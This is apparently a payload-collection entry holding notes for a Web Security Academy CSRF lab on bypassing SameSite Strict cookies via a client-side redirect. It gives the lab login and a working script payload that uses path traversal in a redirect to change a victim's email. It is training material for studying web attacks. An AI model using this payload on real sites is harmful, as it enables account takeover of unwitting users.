@@ -1,0 +1,29 @@
+id: wsa/csrf/lab-10/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Csrf
+tags:
+- wsa
+- csrf
+source_repo: Web-Security-Academy-Series
+source_path: csrf/lab-10/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/csrf/lab-10/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: 5073fb41089268ff58e62b397482851c4dd8846fbad5d672a9c5294beac996cb
+ingest_hash: 5073fb41089268ff58e62b397482851c4dd8846fbad5d672a9c5294beac996cb
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  Lab #10 - SameSite Strict bypass via client-side redirect
+
+  Goal - Exploit CSRF to change the victim's email address.
+
+  Creds - wiener:peter
+
+  Analysis:
+
+  <script>
+     document.location="https://0aaf00af03e122ac81887f1000cf00ba.web-security-academy.net/post/comment/confirmation?postId=../../my-account/change-email?email=test2%40test.ca%26submit=1";
+  </script>
